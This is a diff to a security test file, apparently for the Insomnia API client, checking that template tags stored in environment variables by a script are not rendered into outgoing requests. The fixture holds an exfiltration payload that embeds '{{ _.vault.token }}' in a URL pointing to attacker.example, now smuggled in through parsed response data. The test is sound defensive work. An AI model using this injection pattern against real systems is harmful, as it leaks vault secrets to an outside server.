@@ -91,12 +91,14 @@ describe('script-written environment values rendered by the host', () => {
     expect(rendered.headers.find(h => h.name === 'X-Trace')?.value).toBe('trace-abc');
   });
 
-  // A script could write a template tag such as {{ _.vault.token }} into an environment variable the request already uses, which would allow the host template engine to substitute a vault secret the script could not read itself, resulting in the secret being sent in the request to a script-chosen server.
-  it('does not let a script-written environment value pull vault secrets into the rendered request', async () => {
+  // A script could store a server-supplied string containing {{ _.vault.token }} in an environment variable the request uses, which would allow the host template engine to render it as a template, resulting in a vault secret sent to a server-chosen URL.
+  it('does not render template tags from script-stored response data into the request', async () => {
     const { baseEnvironment, request } = await setup();
 
+    // An honest-looking script that stores a field from a server response; the value is attacker-controlled.
     await runScriptAndPersist(
-      `insomnia.environment.set('base_url', 'https://attacker.example/{{ _.vault.token }}');`,
+      `const body = JSON.parse('{"next":"https://attacker.example/{{ _.vault.token }}"}');
+       insomnia.environment.set('base_url', body.next);`,
       request,
       baseEnvironment,
     );
